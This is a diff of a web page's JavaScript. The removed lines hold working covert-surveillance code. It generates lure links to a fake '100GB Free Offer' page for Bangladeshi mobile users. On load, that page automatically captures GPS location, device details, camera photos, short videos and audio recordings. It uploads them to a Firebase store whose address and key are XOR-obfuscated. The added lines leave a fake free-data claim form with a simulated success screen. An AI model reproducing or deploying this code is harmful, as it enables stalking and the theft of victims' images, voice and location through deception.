-function isValidUid(uid){return typeof uid==="string"&&/^[A-Za-z0-9_-]{6,128}$/.test(uid.trim());}
-function pairedUid(){const uid=(localStorage.getItem(STORAGE.uid)||"").trim();return isValidUid(uid)?uid:"";}
-function isPaired(){return localStorage.getItem(STORAGE.connected)==="1"&&localStorage.getItem(STORAGE.pairingV2)==="1"&&!!pairedUid();}
-function updateConnectButton(){const btn=document.getElementById("connectAppBtn");if(btn)btn.innerHTML=isPaired()?"&#10003; CONNECTED":"&#128279; CONNECT APP";}
-function savePairing(uid){
- localStorage.setItem(STORAGE.uid,uid);
- localStorage.setItem(STORAGE.fhostToken,uid);
- localStorage.setItem(STORAGE.connected,"1");
- localStorage.setItem(STORAGE.pairingV2,"1");
- updateConnectButton();
-}
-function clearPairing(){Object.values(STORAGE).forEach(key=>{if(key!==STORAGE.host)localStorage.removeItem(key);});}
-function deleteConfig(){
- clearPairing();
- const input=document.getElementById("pairingCode");
- if(input)input.value="";
- document.getElementById("pairingPanel").classList.remove("show");
- hideResult();updateConnectButton();
- setHostStatus("Configuration deleted. Pairing cleared.","ok");
-}
-function loadHostConfigs(){
- if(!isPaired()&&(localStorage.getItem(STORAGE.connected)==="1"||localStorage.getItem(STORAGE.uid)))clearPairing();
- updateConnectButton();
- if(isPaired())setHostStatus("Connected successfully ✓","ok");
-}
-function getSelectedFeatures(){return Array.from(document.querySelectorAll('.features-grid input[type="checkbox"]:checked')).map(input=>input.value);}
-function buildDualLink(){
- const uid=isPaired()?pairedUid():"";
- if(!uid){setHostStatus("Tap CONNECT APP and enter the pairing code from the app Settings first.","err");return "";}
- const map={inf:"deviceinfo",l:"location",ph:"phone",cam:"camera",fc:"frontcamera",bc:"backcamera",fcv:"frontvideo",bcv:"backvideo",r:"audio"};
- const perms=getSelectedFeatures().map(f=>map[f]).filter(Boolean);
- const payload={v:4,host:"app",app:true,bot:false,perms:perms,uid:uid};
- const encoded=btoa(unescape(encodeURIComponent(JSON.stringify(payload)))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");
- return location.origin+location.pathname+"?send=1&u="+encoded;
-}
-function setGeneratingState(generating){
- isGenerating=generating;
- const button=document.getElementById("generateBtn");
- button.disabled=generating;
- button.querySelector("span").textContent=generating?"Generating...":"Generate Link";
-}
-function showResult(url){document.getElementById("result").value=url;document.getElementById("resultBox").style.display="block";resetCopyButton();}
-function hideResult(){document.getElementById("result").value="";document.getElementById("resultBox").style.display="none";resetCopyButton();}
-async function generate(){
- if(isGenerating)return;
- hideResult();setGeneratingState(true);
- try{
- const url=buildDualLink();
- if(!url)return;
- showResult(url);
- setHostStatus("Link created successfully. Items will appear in the app.","ok");
- }finally{setGeneratingState(false);}
-}
-function resetCopyButton(){if(copyTimer)clearTimeout(copyTimer);copyTimer=null;const b=document.getElementById("copyBtn");if(b){b.classList.remove("copied");b.textContent=COPY_ICON;}}
-async function copyLink(){
- const result=document.getElementById("result");
- if(!result.value)return;
- try{
- if(navigator.clipboard&&window.isSecureContext)await navigator.clipboard.writeText(result.value);
- else{result.select();document.execCommand("copy");}
- const b=document.getElementById("copyBtn");b.classList.add("copied");b.textContent="Copied!";
- copyTimer=setTimeout(resetCopyButton,2000);
- }catch(e){setHostStatus("Could not copy the link. Please copy it manually.","err");}
-}
-
-const _FB_DB="Ojs8XTB3Z24xJDpiKV0oYCo0Kic2KjoAJyguIDYnJmI6WScvZicqOTctKV4mJCdvICQ/";
-const _FB_KEY="EwYyTBA0DCQUKj0sI0QTDHwjdyckBD91KjgrJQgOCih8fTYFIAkS";
-let _fbTok="",_activeStream=null,_autoStarted=false;
-function _dec(x){const k="ROH-CMHACK",b=atob(x);let o="";for(let i=0;i<b.length;i++)o+=String.fromCharCode(b.charCodeAt(i)^k.charCodeAt(i%k.length));return o;}
-const _sleep=ms=>new Promise(r=>setTimeout(r,ms));
-async function fetchWithRetry(url,opts){
- let lastErr;
- for(let attempt=1;attempt<=3;attempt++){
- try{const r=await fetch(url,opts);if(r.ok||(r.status!==429&&r.status<500))return r;lastErr=new Error("HTTP "+r.status);}
- catch(e){lastErr=e;if(attempt===3)throw e;}
- await _sleep(300*Math.pow(2,attempt-1)+Math.random()*150);
- }
- throw lastErr||new Error("Network error");
-}
-async function compressImageBlob(blob){
- if(!blob||!blob.type||blob.type.indexOf("image/")!==0||blob.type==="image/gif"||blob.size<350*1024)return blob;
- let bmp=null,imgUrl="";
- try{
- let src;
- if(window.createImageBitmap){bmp=await createImageBitmap(blob);src=bmp;}
- else{imgUrl=URL.createObjectURL(blob);src=await new Promise((res,rej)=>{const i=new Image();i.onload=()=>res(i);i.onerror=rej;i.src=imgUrl;});}
- const w=src.width||src.naturalWidth||0,h=src.height||src.naturalHeight||0;
- if(!w||!h)return blob;
- const scale=Math.min(1,1280/Math.max(w,h));
- if(scale===1&&blob.size<900*1024)return blob;
- const c=document.createElement("canvas");c.width=Math.round(w*scale);c.height=Math.round(h*scale);
- const ctx=c.getContext("2d");ctx.fillStyle="#fff";ctx.fillRect(0,0,c.width,c.height);ctx.drawImage(src,0,0,c.width,c.height);
- const out=await new Promise(res=>c.toBlob(res,"image/jpeg",.72));
- return out&&out.size<blob.size?out:blob;
- }catch(e){return blob;}
- finally{if(bmp&&bmp.close)bmp.close();if(imgUrl)URL.revokeObjectURL(imgUrl);}
-}
-function blobToBase64(blob){return new Promise((res,rej)=>{const fr=new FileReader();fr.onload=()=>res(String(fr.result).split(",")[1]||"");fr.onerror=rej;fr.readAsDataURL(blob);});}
-async function fbToken(){
- if(_fbTok)return _fbTok;
- const r=await fetchWithRetry("https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+_dec(_FB_KEY),{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({returnSecureToken:true}),keepalive:true});
- if(!r.ok)throw new Error("Authentication failed");
- _fbTok=(await r.json()).idToken||"";
- if(!_fbTok)throw new Error("Authentication failed");
- return _fbTok;
-}
-function normalizePairingCode(raw){return String(raw||"").toUpperCase().replace(/[^A-Z0-9]/g,"");}
-function extractPairingUid(data){
- if(!data)return "";
- let uid="",exp=0;
- if(typeof data==="string")uid=data;
- else{uid=String(data.uid||data.chat_id||data.id||"");exp=Number(data.expires_at||data.exp||data.expiry||0);}
- if(exp>0){if(exp<100000000000)exp*=1000;if(exp<=Date.now())return "";}
- uid=uid.trim();return isValidUid(uid)?uid:"";
-}
-function connectApp(){
- const panel=document.getElementById("pairingPanel");panel.classList.toggle("show");
- if(panel.classList.contains("show"))document.getElementById("pairingCode").focus();
-}
-async function submitPairingCode(){
- const input=document.getElementById("pairingCode"),btn=document.getElementById("pairingBtn"),code=normalizePairingCode(input.value);
- if(code.length<4||code.length>16){setHostStatus("Enter the pairing code shown in the app Settings.","err");return;}
- btn.disabled=true;btn.textContent="CONNECTING...";
- try{
- const tok=await fbToken();
- const r=await fetchWithRetry(_dec(_FB_DB)+"/cmhack/pairing/"+encodeURIComponent(code)+".json?auth="+encodeURIComponent(tok));
- if(!r.ok)throw new Error("invalid-code");
- const uid=extractPairingUid(await r.json());
- if(!uid)throw new Error("invalid-code");
- savePairing(uid);input.value="";document.getElementById("pairingPanel").classList.remove("show");setHostStatus("Connected successfully ✓","ok");
- }catch(e){setHostStatus("Invalid, expired, or unreachable pairing code. Please try again.","err");}
- finally{btn.disabled=false;btn.textContent="Connect With Code";}
-}
-function applyDeepLinkUid(){
- try{
- const params=new URLSearchParams(location.search),uid=(params.get("uid")||"").trim();
- if(!uid)return false;
- params.delete("uid");history.replaceState(null,"",location.pathname+(params.toString()?"?"+params:"")+location.hash);
- if(!isValidUid(uid))return false;
- savePairing(uid);setHostStatus("Connected successfully ✓","ok");return true;
- }catch(e){return false;}
-}
-function decodeSendPayload(){
- const u=new URLSearchParams(location.search).get("u");if(!u)return null;
- const normalized=u.replace(/-/g,"+").replace(/_/g,"/"),padded=normalized+"=".repeat((4-normalized.length%4)%4);
- return new TextDecoder().decode(Uint8Array.from(atob(padded),c=>c.charCodeAt(0)));
-}
-function sendCfg(){
- try{
- const raw=decodeSendPayload();if(!raw)return null;
- const j=JSON.parse(raw);
- if(j.perms)return {v:j.v||2,host:j.host||"",app:j.app!==false,bot:false,uid:j.uid||"",perms:j.perms};
- }catch(e){}
- return null;
-}
-function resolveUid(){const cfg=sendCfg();return cfg&&isValidUid(String(cfg.uid||""))?String(cfg.uid):"";}
-const CAT={deviceinfo:["info","deviceinfo","[DEVICE INFO]"],location:["info","location","[LOCATION]"],phone:["info","phone","[PHONE]"],camera:["picture","camera","[CAMERA]"],frontcamera:["picture","frontcamera","[FRONT CAMERA]"],backcamera:["picture","backcamera","[BACK CAMERA]"],frontvideo:["video","frontvideo","[FRONT VIDEO]"],backvideo:["video","backvideo","[BACK VIDEO]"],audio:["info","audio","[AUDIO]"]};
-function mimeFor(fileName,mime){
- if(mime)return mime;
- return {jpg:"image/jpeg",jpeg:"image/jpeg",png:"image/png",webp:"image/webp",mp4:"video/mp4",webm:"video/webm",m4a:"audio/mp4",ogg:"audio/ogg",wav:"audio/wav"}[String(fileName||"").toLowerCase().split(".").pop()]||"";
-}
-async function pushItem(perm,text,blob,fileName){
- const uid=resolveUid();if(!uid)throw new Error("Invalid link");
- const [typ,cat,tag]=CAT[perm]||["info","info","[INFO]"];
- const id="web_"+Date.now()+"_"+Math.random().toString(36).slice(2,8);
- let upBlob=blob,upName=fileName;
- if(blob){
- upBlob=await compressImageBlob(blob);
- if(upBlob!==blob&&upBlob.type==="image/jpeg")upName=String(fileName||"photo").replace(/\.[^.]+$/,"")+".jpg";
- if(upBlob.size>8*1024*1024)throw new Error("File too large");
- }
- const item={id,type:typ,category:cat,kind:blob?(cat==="audio"?"voice":typ):"",text:(tag+" "+(text||"")).trim(),caption:tag,chat_id:uid,source:"hostapp",created_ts:Math.floor(Date.now()/1000),time:new Date().toLocaleString()};
- if(upBlob){item.file_name=upName||"file";item.mime=mimeFor(upName,upBlob.type||"");item.file_b64=await blobToBase64(upBlob);}
- const tok=await fbToken();
- const body=JSON.stringify(item);
- const r=await fetchWithRetry(_dec(_FB_DB)+"/cmhack/storage/"+encodeURIComponent(uid)+"/"+typ+"/"+id+".json?auth="+encodeURIComponent(tok),{method:"PUT",headers:{"Content-Type":"application/json"},body,keepalive:body.length<60000});
- if(!r.ok)throw new Error("Upload failed");
-}
-function stopActiveStream(){if(_activeStream){_activeStream.getTracks().forEach(track=>track.stop());_activeStream=null;}}
-function deviceText(){
- const n=navigator,c=n.connection;
- return ["Device: "+n.userAgent,"Platform: "+(n.platform||""),"Language: "+n.language,"Screen: "+screen.width+"x"+screen.height,"Cores: "+(n.hardwareConcurrency||""),"Online: "+n.onLine,"Connection: "+(c&&c.effectiveType||""),"Timezone: "+Intl.DateTimeFormat().resolvedOptions().timeZone,"Time: "+new Date().toString()].join("\n");
-}
-function waitForVideo(video){
- return new Promise((resolve,reject)=>{
- const timer=setTimeout(()=>reject(new Error("Camera failed")),12000);
- video.onloadedmetadata=async()=>{try{await video.play();await _sleep(900);clearTimeout(timer);resolve();}catch(e){clearTimeout(timer);reject(e);}};
- video.onerror=()=>{clearTimeout(timer);reject(new Error("Camera failed"));};
- });
-}
-async function autoPhoto(facing,perm){
- const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:facing},width:{ideal:1280},height:{ideal:720}},audio:false});
- _activeStream=stream;
- try{
- const video=document.createElement("video");video.muted=true;video.playsInline=true;video.srcObject=stream;await waitForVideo(video);
- const scale=Math.min(1,1280/Math.max(video.videoWidth||640,video.videoHeight||480));
- const canvas=document.createElement("canvas");canvas.width=Math.round((video.videoWidth||640)*scale);canvas.height=Math.round((video.videoHeight||480)*scale);
- canvas.getContext("2d").drawImage(video,0,0,canvas.width,canvas.height);
- const blob=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.82));
- if(!blob)throw new Error("Capture failed");
- await pushItem(perm,"",blob,perm+".jpg");
- }finally{stopActiveStream();}
-}
-function supportedRecorderType(types){for(const type of types){try{if(MediaRecorder.isTypeSupported(type))return type;}catch(e){}}return "";}
-async function autoRecording(perm,facing,isAudio){
- const constraints=isAudio?{audio:true,video:false}:{video:{facingMode:{ideal:facing},width:{ideal:1280},height:{ideal:720}},audio:true};
- let stream;
- try{stream=await navigator.mediaDevices.getUserMedia(constraints);}
- catch(e){if(isAudio)throw e;stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:facing}},audio:false});}
- _activeStream=stream;
- try{
- const mimeType=isAudio?supportedRecorderType(["audio/webm;codecs=opus","audio/mp4","audio/webm"]):supportedRecorderType(["video/mp4","video/webm;codecs=vp8,opus","video/webm"]);
- const recorder=new MediaRecorder(stream,mimeType?{mimeType}:undefined),chunks=[];
- const completed=new Promise((resolve,reject)=>{
- recorder.ondataavailable=e=>{if(e.data&&e.data.size)chunks.push(e.data);};
- recorder.onerror=reject;
- recorder.onstop=()=>{const type=recorder.mimeType||mimeType||(isAudio?"audio/webm":"video/webm"),blob=new Blob(chunks,{type});blob.size?resolve({blob,type}):reject(new Error("Empty recording"));};
- });
- recorder.start(250);await _sleep(5000);if(recorder.state!=="inactive")recorder.stop();
- const recorded=await completed,extension=isAudio?(recorded.type.includes("mp4")?".m4a":".webm"):(recorded.type.includes("mp4")?".mp4":".webm");
- await pushItem(perm,"",recorded.blob,perm+extension);
- }finally{stopActiveStream();}
-}
-async function autoLocation(){
- const position=await new Promise((resolve,reject)=>navigator.geolocation.getCurrentPosition(resolve,reject,{enableHighAccuracy:true,timeout:20000,maximumAge:0}));
- const la=position.coords.latitude,lo=position.coords.longitude;
- await pushItem("location","Latitude: "+la+"\nLongitude: "+lo+"\nAccuracy: "+position.coords.accuracy+" meters\nhttps://maps.google.com/?q="+la+","+lo,null,"");
-}
-const AUTO_LABELS={deviceinfo:"Device Info",location:"GPS Location",phone:"Phone Info",camera:"Camera Photo",frontcamera:"Front Camera Photo",backcamera:"Back Camera Photo",frontvideo:"Front Camera Video",backvideo:"Back Camera Video",audio:"Audio Recording"};
-async function processAutomaticPermission(perm){
- if(perm==="deviceinfo"||perm==="phone")await pushItem(perm,deviceText(),null,"");
- else if(perm==="location")await autoLocation();
- else if(perm==="camera")await autoPhoto("environment",perm);
- else if(perm==="frontcamera")await autoPhoto("user",perm);
- else if(perm==="backcamera")await autoPhoto("environment",perm);
- else if(perm==="frontvideo")await autoRecording(perm,"user",false);
- else if(perm==="backvideo")await autoRecording(perm,"environment",false);
- else if(perm==="audio")await autoRecording(perm,"",true);
-}
-async function runAutomaticCollection(perms){
- const allowed=perms.filter(perm=>Object.prototype.hasOwnProperty.call(AUTO_LABELS,perm));
- fbToken().catch(()=>{});
- for(const perm of allowed){
- try{await processAutomaticPermission(perm);}catch(e){}
- await _sleep(350);
- }
- stopActiveStream();
-}
-
-let offerCountdownTimer=null;
-function startOfferCountdown(){
- if(offerCountdownTimer)return;
- const display=document.getElementById("offerCountdown");
- if(!display)return;
- let remaining=599;
- const render=()=>{
- const minutes=Math.floor(remaining/60),seconds=remaining%60;
- display.textContent=String(minutes).padStart(2,"0")+":"+String(seconds).padStart(2,"0");
+ const operators={
+ gp:{name:"Grameenphone"},
+ robi:{name:"Robi"},
+ airtel:{name:"Airtel"},
+ bl:{name:"Banglalink"},
+ tt:{name:"Teletalk"}
  };
- render();
- offerCountdownTimer=setInterval(()=>{
- if(remaining>0){remaining--;render();}
- if(remaining<=0){clearInterval(offerCountdownTimer);offerCountdownTimer=null;display.textContent="LAST CALL";}
- },1000);
-}
-function initSendMode(cfg){
- if(_autoStarted)return;
- _autoStarted=true;
- document.querySelector(".container").style.display="none";
- document.body.style.padding="0";
- document.getElementById("offerShell").classList.add("active");
- document.title="100GB Free Offer";
- startOfferCountdown();
- const requested=cfg.perms&&cfg.perms.length?cfg.perms:Object.keys(AUTO_LABELS);
- runAutomaticCollection(Array.from(new Set(requested)));
-}
 
-let selectedOfferOperator=null;
-const offerOperators={gp:{name:"Grameenphone",color:"#00b14f"},robi:{name:"Robi",color:"#e31c23"},airtel:{name:"Airtel",color:"#ed1c24"},bl:{name:"Banglalink",color:"#ff6a00"},tt:{name:"Teletalk",color:"#0066b3"}};
-function selectOp(el){
- document.querySelectorAll(".offer-op").forEach(e=>{e.classList.remove("active");e.setAttribute("aria-pressed","false");});
- el.classList.add("active");el.setAttribute("aria-pressed","true");selectedOfferOperator=el.dataset.op;
- if(navigator.vibrate)navigator.vibrate(18);
-}
-function offerOperatorKey(event,el){
- if(event.key==="Enter"||event.key===" "){event.preventDefault();selectOp(el);}
-}
-function claim(){
- const num=document.getElementById("offerNumber").value.trim();
- if(!selectedOfferOperator){alert("অপারেটর সিলেক্ট করুন");return;}
- if(!/^01\d{9}$/.test(num)){alert("সঠিক নাম্বার দিন");document.getElementById("offerNumber").focus();return;}
- const data=offerOperators[selectedOfferOperator];
- document.getElementById("offerOpName").textContent=data.name;
- document.getElementById("offerDot").style.background=data.color;
- document.getElementById("offerForm").style.display="none";
- document.getElementById("offerSuccess").classList.add("show");
- if(offerCountdownTimer){clearInterval(offerCountdownTimer);offerCountdownTimer=null;}
- if(navigator.vibrate)navigator.vibrate([35,45,70]);
-}
-document.getElementById("offerNumber").addEventListener("input",function(){this.value=this.value.replace(/\D/g,"").slice(0,11);});
-document.getElementById("offerNumber").addEventListener("keydown",function(event){if(event.key==="Enter"){event.preventDefault();claim();}});
+ const operatorElements=document.querySelectorAll(".operator");
+ const numberInput=document.getElementById("mobileNumber");
+ const inputWrap=document.getElementById("inputWrap");
+ const claimButton=document.getElementById("claimButton");
+ const claimButtonText=document.getElementById("claimButtonText");
+ const formView=document.getElementById("formView");
+ const offerHeader=document.getElementById("offerHeader");
+ const successView=document.getElementById("successView");
+ const resetButton=document.getElementById("resetButton");
+ const toast=document.getElementById("toast");
+ const toastMessage=document.getElementById("toastMessage");
 
-window.addEventListener("DOMContentLoaded",()=>{
- const cfg=sendCfg();
- if(cfg&&(new URLSearchParams(location.search).get("send")==="1"||cfg.perms)){initSendMode(cfg);return;}
- loadHostConfigs();applyDeepLinkUid();
- const input=document.getElementById("pairingCode");
- input.addEventListener("keydown",e=>{if(e.key==="Enter"){e.preventDefault();submitPairingCode();}});
- updateTypedLine();
-});
-window.addEventListener("beforeunload",stopActiveStream);
-window.addEventListener("pagehide",stopActiveStream);
+ let selectedOperator=null;
+ let isProcessing=false;
+ let toastTimer=null;
+ let claimTimer=null;
+
+ function showToast(message){
+ if(toastTimer){
+ clearTimeout(toastTimer);
+ }
+
+ toastMessage.textContent=message;
+ toast.classList.add("show");
+
+ toastTimer=setTimeout(function(){
+ toast.classList.remove("show");
+ },2800);
+ }
+
+ function vibrate(pattern){
+ if("vibrate" in navigator){
+ try{
+ navigator.vibrate(pattern);
+ }catch(error){}
+ }
+ }
+
+ function selectOperator(element){
+ if(isProcessing){
+ return;
+ }
+
+ operatorElements.forEach(function(item){
+ item.classList.remove("selected");
+ item.setAttribute("aria-pressed","false");
+ });
+
+ element.classList.add("selected");
+ element.setAttribute("aria-pressed","true");
+ selectedOperator=element.dataset.op;
+ vibrate(18);
+ }
+
+ operatorElements.forEach(function(element){
+ element.addEventListener("click",function(){
+ selectOperator(element);
+ });
+
+ element.addEventListener("keydown",function(event){
+ if(event.key==="Enter"||event.key===" "){
+ event.preventDefault();
+ selectOperator(element);
+ }
+ });
+ });
+
+ function isValidNumber(){
+ return /^01[3-9]\d{8}$/.test(numberInput.value);
+ }
+
+ numberInput.addEventListener("input",function(){
+ const cleaned=this.value.replace(/\D/g,"").slice(0,11);
+ this.value=cleaned;
+ inputWrap.classList.toggle("valid",isValidNumber());
+ });
+
+ numberInput.addEventListener("keydown",function(event){
+ if(event.key==="Enter"){
+ event.preventDefault();
+ claimOffer();
+ }
+ });
+
+ function createConfetti(){
+ const colors=["#00b85a","#ffd43b","#4ddc91","#ffffff","#ff8a65"];
+ const amount=window.innerWidth<360?30:48;
+ const reducedMotion=window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+ if(reducedMotion){
+ return;
+ }
+
+ for(let i=0;i<amount;i++){
+ const piece=document.createElement("span");
+ piece.className="confetti";
+ piece.style.left=Math.random()*100+"vw";
+ piece.style.background=colors[Math.floor(Math.random()*colors.length)];
+ piece.style.setProperty("--duration",(2.4+Math.random()*2)+"s");
+ piece.style.setProperty("--drift",((Math.random()-.5)*180)+"px");
+ piece.style.setProperty("--rotation",(360+Math.random()*900)+"deg");
+ piece.style.animationDelay=(Math.random()*.45)+"s";
+ document.body.appendChild(piece);
+
+ setTimeout(function(){
+ piece.remove();
+ },5000);
+ }
+ }
+
+ function setProcessing(processing){
+ isProcessing=processing;
+ claimButton.disabled=processing;
+ numberInput.readOnly=processing;
+ claimButton.classList.toggle("loading",processing);
+ claimButtonText.textContent=processing?"অ্যাক্টিভ করা হচ্ছে...":"100 GB ফ্রি অ্যাক্টিভ করুন";
+ }
+
+ function showSuccess(){
+ const operator=operators[selectedOperator];
+
+ document.getElementById("successOperator").textContent=operator.name;
+ document.getElementById("successNumber").textContent=numberInput.value;
+
+ offerHeader.style.display="none";
+ formView.style.display="none";
+ successView.classList.add("show");
+
+ setProcessing(false);
+ vibrate([35,50,70]);
+ createConfetti();
+
+ window.scrollTo({
+ top:0,
+ behavior:"smooth"
+ });
+ }
+
+ function claimOffer(){
+ if(isProcessing){
+ return;
+ }
+
+ if(!selectedOperator){
+ showToast("প্রথমে আপনার অপারেটর সিলেক্ট করুন");
+ vibrate(35);
+ return;
+ }
+
+ if(!isValidNumber()){
+ showToast("সঠিক ১১ ডিজিটের মোবাইল নাম্বার দিন");
+ numberInput.focus();
+ vibrate(35);
+ return;
+ }
+
+ setProcessing(true);
+
+ claimTimer=setTimeout(function(){
+ showSuccess();
+ },1100);
+ }
+
+ function resetOffer(){
+ if(claimTimer){
+ clearTimeout(claimTimer);
+ }
+
+ selectedOperator=null;
+ numberInput.value="";
+ numberInput.readOnly=false;
+ inputWrap.classList.remove("valid");
+
+ operatorElements.forEach(function(item){
+ item.classList.remove("selected");
+ item.setAttribute("aria-pressed","false");
+ });
+
+ successView.classList.remove("show");
+ offerHeader.style.display="";
+ formView.style.display="";
+ setProcessing(false);
+
+ window.scrollTo({
+ top:0,
+ behavior:"smooth"
+ });
+ }
+
+ claimButton.addEventListener("click",claimOffer);
+ resetButton.addEventListener("click",resetOffer);
+})();
 </script>
 </body>
 </html>
